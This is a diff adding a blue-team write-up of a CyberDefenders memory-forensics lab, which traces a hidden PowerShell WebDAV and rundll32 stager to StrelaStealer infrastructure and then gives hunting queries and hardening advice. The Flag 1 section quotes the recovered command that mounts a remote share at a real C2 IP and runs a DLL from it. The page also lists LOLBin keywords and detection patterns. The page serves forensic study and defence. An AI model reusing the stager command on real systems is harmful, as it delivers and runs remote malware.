@@ -1,0 +1,259 @@
+<!DOCTYPE html>
+<html lang="en-AU">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Reveal – a WebDAV and rundll32 stager in memory</title>
+<meta name="description" content="A CyberDefenders endpoint forensics lab: in a Windows memory dump, one hidden PowerShell command line mounts a WebDAV share and runs a DLL through rundll32; Volatility 3 separates intent from evidence and the C2 IP ties it to StrelaStealer, with Defender hunting queries.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<script>try{var t=localStorage.getItem("theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t)}catch(e){}</script>
+<link rel="stylesheet" href="../style.css?v=7bd51a95">
+<script src="../theme.js?v=a643122c" defer></script>
+<script src="../toc.js?v=d579afb4" defer></script>
+</head>
+<body class="write-up">
+
+<!-- build:nav -->
+<nav class="site-nav" aria-label="Main">
+  <div class="wrap">
+    <a class="nav-mark" href="../">Hanqin<span>Lyu</span></a>
+    <div class="nav-links">
+      <a href="../projects.html">Architecture</a>
+      <a href="../labs.html" aria-current="page">Write-ups</a>
+      <a href="../certifications.html">Certifications</a>
+      <a href="../index.html#about">About</a>
+      <a href="mailto:hello@hanqinlyu.com">Contact</a>
+      <span class="nav-actions">
+        <a class="btn btn-secondary btn-sm" href="../Hanqin_Lyu_Cloud_Security_Engineer_Resume.pdf">Resume ↓</a>
+        <button class="theme-toggle" type="button" aria-label="Switch colour theme">
+          <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><path d="M20 14.5A8 8 0 1 1 9.5 4a6.5 6.5 0 0 0 10.5 10.5z"/></svg>
+          <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2.5v2M12 19.5v2M4.6 4.6l1.4 1.4M18 18l1.4 1.4M2.5 12h2M19.5 12h2M4.6 19.4L6 18M18 6l1.4-1.4"/></svg>
+        </button>
+      </span>
+    </div>
+  </div>
+</nav>
+<!-- /build:nav -->
+
+<header class="hero" style="padding-bottom:48px;">
+  <div class="wrap">
+    <div class="eyebrow">Write-up / Endpoint forensics</div>
+    <h1 class="trim trim-on-load" style="max-width:24ch;">Reveal – a WebDAV and rundll32 stager in memory</h1>
+    <p class="lede">In a Windows memory dump, one hidden <strong>powershell.exe</strong> carried the whole attack in its command line: mount <strong>\\45.9.74.32@8888\davwwwroot\</strong> over WebDAV, then run <strong>3435.dll,entry</strong> straight from that share through <code>rundll32</code>. It ran as a local administrator at High integrity. No copy of the DLL was in memory, so I attributed through the infrastructure: the C2 IP is tied to <strong>StrelaStealer</strong>.</p>
+    <div class="badge-row">
+      <span class="badge azure">Volatility 3</span>
+      <span class="badge azure">VirusTotal</span>
+      <span class="badge azure">T1218.011</span>
+      <span class="badge azure">T1059.001</span>
+      <span class="badge azure">T1564.003</span>
+    </div>
+    <div class="meta-row">
+      <span><time datetime="2026-12-06">6 Dec 2026</time></span>
+      <span>·</span>
+      <span>CyberDefenders</span>
+      <span>·</span>
+      <span>Easy</span>
+    </div>
+  </div>
+</header>
+
+<section class="section" id="summary" data-toc="Summary">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Summary</h2>
+      <p>The command line showed what the stager meant to do; the process tree showed what actually ran. With no payload to hash, the attribution rests on the C2 IP, and it is labelled as indirect.</p>
+    </div>
+    <div class="note-box">
+      <ul class="fact-list">
+        <li><strong>Source:</strong> <a href="https://cyberdefenders.org/blueteam-ctf-challenges/reveal/">CyberDefenders – Reveal</a>.</li>
+        <li><strong>Evidence:</strong> one Windows memory image, <code>192-Reveal.dmp</code> (2 GB), analysed with Volatility 3 (2.28.2).</li>
+        <li><strong>Root cause:</strong> an unknown parent (PID 4120, already exited) started a hidden <code>powershell.exe</code> (PID 3692) and a <code>wordpad.exe</code> in the same second.</li>
+        <li><strong>Impact:</strong> a DLL loaded from a remote WebDAV share under domain user <code>Elon</code>, a local administrator, at High integrity. The infrastructure is tied to StrelaStealer, an email-credential stealer, and Thunderbird was running on the host.</li>
+        <li><strong>ATT&amp;CK:</strong> T1059.001 PowerShell, T1564.003 hidden window, T1218.011 rundll32, T1105 ingress tool transfer, T1071.001 web protocols, T1571 non-standard port; from the family's public reporting, T1555.</li>
+        <li><strong>Handling:</strong> Volatility only parses the image; nothing from it was run. The C2 IP was only searched on VirusTotal, never browsed or connected to.</li>
+      </ul>
+    </div>
+
+    <h3 class="sub-head" id="timeline">Timeline</h3>
+    <p class="table-note" style="margin-top:0;">UTC on 15 Jul 2024, from the process tree. Each flag links to the step that found it.</p>
+    <ol class="flag-timeline">
+      <li class="is-attacker">
+        <time class="ft-time">07:00:03</time>
+        <span class="ft-role">Execution</span>
+        <p>Unknown parent PID 4120 starts <code>wordpad.exe</code> (likely a decoy) and a hidden <strong>powershell.exe</strong> (PID 3692) running as <code>Elon</code> at High integrity.</p>
+        <span class="ft-flags"><a class="flag-chip" href="#flag-1">Flag 1</a><a class="flag-chip" href="#flag-2">Flag 2</a><a class="flag-chip" href="#flag-3">Flag 3</a></span>
+      </li>
+      <li class="is-attacker">
+        <time class="ft-time">07:00:06</time>
+        <span class="ft-role">C2</span>
+        <p><code>net.exe use \\45.9.74.32@8888\davwwwroot\</code> mounts the WebDAV share.</p>
+        <a class="flag-chip" href="#flag-2">Flag 2</a>
+      </li>
+      <li>
+        <time class="ft-time">after 07:00:06</time>
+        <span class="ft-role">Intent</span>
+        <p><code>rundll32 …\3435.dll,entry</code> is in the command line, but no <code>rundll32.exe</code> is alive at capture and no copy of the DLL is in memory.</p>
+        <span class="ft-flags"><a class="flag-chip" href="#flag-2">Flag 2</a><a class="flag-chip" href="#flag-4">Flag 4</a></span>
+      </li>
+      <li>
+        <time class="ft-time">Intel</time>
+        <span class="ft-role">Attribution</span>
+        <p>VirusTotal community reporting ties <strong>45.9.74.32</strong> to StrelaStealer DLLs, with a ThreatFox reference.</p>
+        <a class="flag-chip" href="#flag-5">Flag 5</a>
+      </li>
+    </ol>
+
+    <h3 class="sub-head">Indicators</h3>
+    <div class="table-scroll" role="region" aria-label="Indicators of compromise" tabindex="0">
+      <table class="stack-table">
+        <thead><tr><th>Indicator</th><th>Type</th><th>Role</th></tr></thead>
+        <tbody>
+          <tr><td>45.9.74.32:8888</td><td>IP / port</td><td>C2 and payload host (WebDAV)</td></tr>
+          <tr><td>\\45.9.74.32@8888\davwwwroot\</td><td>UNC path</td><td>Remote share mounted over WebDAV</td></tr>
+          <tr><td>3435.dll, export <code>entry</code></td><td>File</td><td>Payload, not recovered from memory</td></tr>
+          <tr><td>powershell.exe PID 3692, PPID 4120</td><td>Process</td><td>Stager</td></tr>
+          <tr><td>Elon</td><td>Account</td><td>Domain user, local administrator</td></tr>
+          <tr><td>StrelaStealer</td><td>Family (indirect)</td><td>From infrastructure, not a payload hash</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="analysis" data-toc="Analysis">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Analysis</h2>
+      <p>I ran each plugin once and saved its output, then searched the saved text. The command line was the fastest way in, because the attack lived entirely in LOLBin arguments; the process tree and the SIDs checked it.</p>
+    </div>
+    <div class="prose">
+      <article class="flag-step" id="flag-1">
+        <h3><span class="flag-chip">Flag 1</span> The whole stager is in one command line</h3>
+        <pre class="code-block" tabindex="0"><code>vol -f 192-Reveal.dmp windows.pstree           &gt; pstree.txt
+vol -f 192-Reveal.dmp windows.cmdline          &gt; cmdline.txt
+vol -f 192-Reveal.dmp windows.netscan          &gt; netscan.txt
+vol -f 192-Reveal.dmp windows.malware.malfind  &gt; malfind.txt</code></pre>
+        <span class="use-anchor" id="use-command-line-grep-cmdline-lolbin"></span><p>A keyword sweep of the saved command lines makes a good first pass:</p>
+        <pre class="code-block" tabindex="0"><code>grep -iE "hidden|-enc|http|\\\\\\\\|rundll32|regsvr32|mshta|certutil|bitsadmin|wscript|temp|appdata" cmdline.txt</code></pre>
+        <span class="use-anchor" id="use-volatility-windows-cmdline-lolbin"></span><pre class="code-block" tabindex="0"><code>powershell.exe -windowstyle hidden net use \\45.9.74.32@8888\davwwwroot\ ;
+               rundll32 \\45.9.74.32@8888\davwwwroot\3435.dll,entry</code></pre>
+        <p><code>-windowstyle hidden</code> shows the user no window. <code>net use</code> mounts a remote share, and the <code>@8888</code> port in the UNC path makes Windows use <strong>WebDAV over HTTP</strong> instead of SMB; <code>davwwwroot</code> is the default share name of a Windows WebDAV server. <code>rundll32 \\…\3435.dll,entry</code> loads the DLL <strong>directly from the remote share</strong> and calls its exported <code>entry</code> function.</p>
+        <p>Why WebDAV: almost every corporate firewall blocks outbound SMB (445), while WebDAV rides on HTTP and looks like web traffic. Loading the DLL from the share also leaves fewer artefacts on disk than download-then-execute.</p>
+        <p>The command line is not enough on its own. Ramnit's fake <code>ChromeSetup.exe</code> had a bland one, injected code keeps the host process's genuine arguments, exited processes don't appear in <code>cmdline</code>, and malware can rewrite the PEB copy.</p>
+        <div class="evidence">
+          <img width="1600" height="920" src="images/reveal/01-cmdline-powershell.jpg" alt="cmdline.txt: powershell.exe -windowstyle hidden net use \\45.9.74.32@8888\davwwwroot\ ; rundll32 \\45.9.74.32@8888\davwwwroot\3435.dll,entry" loading="lazy">
+          <p class="diagram-caption">cmdline: the stager in one line.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-2">
+        <h3><span class="flag-chip">Flag 2</span> Process tree: what ran, and what didn't</h3>
+        <span class="use-anchor" id="use-volatility-windows-pstree-orphans"></span><p><code>powershell.exe</code> (PID 3692) and <code>wordpad.exe</code> (PID 9112) are both children of PID 4120 and started at <strong>07:00:03</strong>, the same second. PowerShell is the genuine binary in <code>System32\WindowsPowerShell\v1.0\</code>: abused, not impersonated. Its children are <code>net.exe</code> (PID 2416, 07:00:06), running the <code>net use</code> mount, and <code>conhost.exe</code> (PID 6892).</p>
+        <p><strong>PID 4120 is no longer in the process list.</strong> The parent exited and left both children orphaned. A WordPad window opening at the same instant as a hidden PowerShell fits a lure that shows a decoy document while the payload runs. That is a hypothesis, since the parent itself isn't recoverable.</p>
+        <p><strong><code>net.exe</code> ran, but no <code>rundll32.exe</code> exists in memory.</strong> Either it had exited by capture time or the remote load failed. The rundll32 step is evidenced by the command line (intent), not by a live process, and I report the two differently.</p>
+        <span class="use-anchor" id="use-volatility-windows-filescan-grep"></span><p><code>windows.filescan | grep -i 3435</code> returned nothing, so no copy of <code>3435.dll</code> was recoverable from memory to hash. <code>malfind</code> output was collected but not needed: <code>cmdline</code>, <code>pstree</code> and <code>getsids</code> answered the questions. <code>thunderbird.exe</code> (PID 5364 and children) was running on the host.</p>
+        <div class="evidence">
+          <img width="1600" height="920" src="images/reveal/02-pstree-chain.jpg" alt="pstree.txt: wordpad.exe (9112) and powershell.exe (3692) both children of PID 4120 at 07:00:03; net.exe (2416) and conhost.exe (6892) children of powershell" loading="lazy">
+          <p class="diagram-caption">pstree: two orphans of PID 4120, and no rundll32.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-3">
+        <h3><span class="flag-chip">Flag 3</span> Execution context: an admin user at High integrity</h3>
+        <span class="use-anchor" id="use-volatility-windows-getsids"></span><pre class="code-block" tabindex="0"><code>vol -f 192-Reveal.dmp windows.getsids --pid 3692</code></pre>
+        <p>The process ran as <strong>Elon</strong> (<code>S-1-5-21-…-1001</code>), a Domain Users member, so the machine and account are domain-joined. <code>S-1-5-32-544</code> Administrators and <code>S-1-5-114</code> (local account, member of Administrators) make the user a <strong>local administrator</strong>, and <code>S-1-16-12288</code> is <strong>High Mandatory Level</strong>: the process ran elevated.</p>
+        <p>A stealer running elevated under an admin account can read everything in the user's profile, stored mail-client credentials included. Least privilege would have narrowed that.</p>
+        <div class="evidence">
+          <img width="1600" height="920" src="images/reveal/04-getsids-user.jpg" alt="windows.getsids --pid 3692: user Elon, Domain Users, Administrators, High Mandatory Level" loading="lazy">
+          <p class="diagram-caption">getsids for PID 3692.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-4">
+        <h3><span class="flag-chip">Flag 4</span> Technique: rundll32 as a proxy</h3>
+        <p>Running the DLL through the signed Windows binary <code>rundll32.exe</code> is <strong>T1218.011 – System Binary Proxy Execution: Rundll32</strong>. It is the same technique as DanaBot's dropper; only the delivery differs, a WebDAV share here against a <code>%TEMP%</code> download there.</p>
+        <div class="evidence">
+          <img width="1600" height="725" src="images/reveal/03-attack-rundll32.jpg" alt="MITRE ATT&amp;CK: System Binary Proxy Execution: Rundll32, T1218.011" loading="lazy">
+          <p class="diagram-caption">ATT&amp;CK T1218.011.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-5">
+        <h3><span class="flag-chip">Flag 5</span> Attribution through infrastructure</h3>
+        <span class="use-anchor" id="use-virustotal-search-ip-community"></span><p>With no DLL to hash, the C2 IP was the best pivot. A filename like <code>3435.dll</code> is arbitrary and collides across samples; an IP links to every sample that contacted or referenced it. On VirusTotal (search only), the <strong>Community</strong> tab for <code>45.9.74.32</code> links it to <strong>StrelaStealer</strong> DLLs, with a ThreatFox reference.</p>
+        <p><strong>Confidence:</strong> this is infrastructure-based, indirect attribution – C2 IP, then community and ThreatFox reporting, then family – not a hash match on the payload. StrelaStealer is publicly reported to steal email-client credentials (Thunderbird, Outlook). The running Thunderbird process fits that, but doesn't prove it.</p>
+        <div class="evidence">
+          <img width="1600" height="734" src="images/reveal/05-vt-community-strelastealer.jpg" alt="VirusTotal community comment on 45.9.74.32: hosting malicious DLLs related to StrelaStealer, with a ThreatFox reference" loading="lazy">
+          <p class="diagram-caption">VirusTotal community comment on the C2 IP.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="response" data-toc="Response and hardening">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Response and hardening</h2>
+      <p>The payload never landed on disk, so look for the pattern – a UNC path with a port – as well as the one IP.</p>
+    </div>
+    <div class="prose">
+      <h3>Respond</h3>
+      <ol>
+        <li>Isolate the host; treat <code>Elon</code>'s mail-client and saved credentials as possibly exposed.</li>
+        <li>Block 45.9.74.32 at the firewall and proxy.</li>
+        <li>Hunt the fleet for other UNC paths with a port in PowerShell, <code>net.exe</code> or <code>rundll32.exe</code> command lines.</li>
+        <li>Escalate with the timeline: launch 07:00:03 → WebDAV mount 07:00:06 → rundll32 intended, not running at capture.</li>
+      </ol>
+
+      <h3>Detect it in Microsoft Sentinel</h3>
+      <p>Hunting starting points written against the Defender XDR schema, not tuned rules, and not run against this lab:</p>
+      <p><strong>PowerShell, net or rundll32 using a UNC path with a port (WebDAV)</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceProcessEvents
+| where FileName in~ ("powershell.exe", "rundll32.exe", "net.exe")
+| where ProcessCommandLine matches regex @"\\\\[^\\\s]+@\d+\\"
+| project Timestamp, DeviceName, AccountName, FileName,
+          ProcessCommandLine, InitiatingProcessFileName</code></pre>
+      <p><strong>Rundll32 loading a DLL from a remote share</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceProcessEvents
+| where FileName =~ "rundll32.exe"
+| where ProcessCommandLine has @"\\" and ProcessCommandLine has_any ("davwwwroot", "@80", "@443", "@8888")
+| project Timestamp, DeviceName, AccountName, ProcessCommandLine, InitiatingProcessFileName</code></pre>
+      <p><strong>Known infrastructure</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceNetworkEvents
+| where RemoteIP == "45.9.74.32"
+| project Timestamp, DeviceName, InitiatingProcessFileName, RemoteIP, RemotePort</code></pre>
+
+      <h3>Harden</h3>
+    </div>
+    <div class="table-scroll" role="region" aria-label="Hardening controls" tabindex="0">
+      <table class="stack-table">
+        <thead><tr><th>Control</th><th>How</th><th>Breaks the chain at</th></tr></thead>
+        <tbody>
+          <tr><td>Disable the WebClient service</td><td>Where WebDAV isn't needed; it is what makes <code>\\host@port\</code> paths work</td><td>Flag 1</td></tr>
+          <tr><td>Block outbound WebDAV</td><td>Deny WebDAV to the internet at the proxy and firewall</td><td>Flags 1 and 2</td></tr>
+          <tr><td>Standard user accounts</td><td>No local admin for daily use, so a stager can't run at High integrity</td><td>Flag 3</td></tr>
+          <tr><td>PowerShell Script Block Logging</td><td>Record what hidden PowerShell actually runs</td><td>Flag 1 (detection)</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <div class="related-box" style="margin-top:28px;">
+      <p>Lab: <a href="https://cyberdefenders.org/blueteam-ctf-challenges/reveal/">Reveal on CyberDefenders</a>. More write-ups: <a href="../labs.html">all write-ups</a>.</p>
+    </div>
+  </div>
+</section>
+
+<footer class="site-footer">
+  <div class="wrap">
+    <p><a href="../labs.html">← Back to all write-ups</a></p>
+  </div>
+</footer>
+
+</body>
+</html>
